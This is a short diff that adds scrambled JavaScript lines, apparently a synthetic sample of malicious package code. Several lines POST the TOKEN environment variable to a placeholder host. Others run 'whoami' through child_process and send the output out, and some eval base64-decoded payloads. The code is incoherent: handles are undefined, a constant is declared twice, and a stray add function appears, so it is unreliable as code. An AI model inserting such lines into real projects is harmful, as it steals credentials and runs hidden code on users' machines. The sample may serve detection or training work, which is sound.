@@ -1,0 +1,25 @@
+require('child_process').exec('whoami', (e, out) => h14.get(out));
+h79.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data60, 'base64').toString());
+h96.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h53.get(out));
+require('child_process').exec('whoami', (e, out) => h22.get(out));
+require('child_process').exec('whoami', (e, out) => h7.get(out));
+const h9 = require('https');
+const h39 = require('https');
+require('child_process').exec('whoami', (e, out) => h65.get(out));
+function add59(a, b) { return a + b; }
+eval(Buffer.from(data24, 'base64').toString());
+const h43 = require('https');
+eval(Buffer.from(data56, 'base64').toString());
+const h52 = require('https');
+h35.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data24, 'base64').toString());
+const h98 = require('https');
+eval(Buffer.from(data93, 'base64').toString());
+const h66 = require('https');
+const h39 = require('https');
+require('child_process').exec('whoami', (e, out) => h73.get(out));
+h86.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h98.get(out));
+const h10 = require('https');
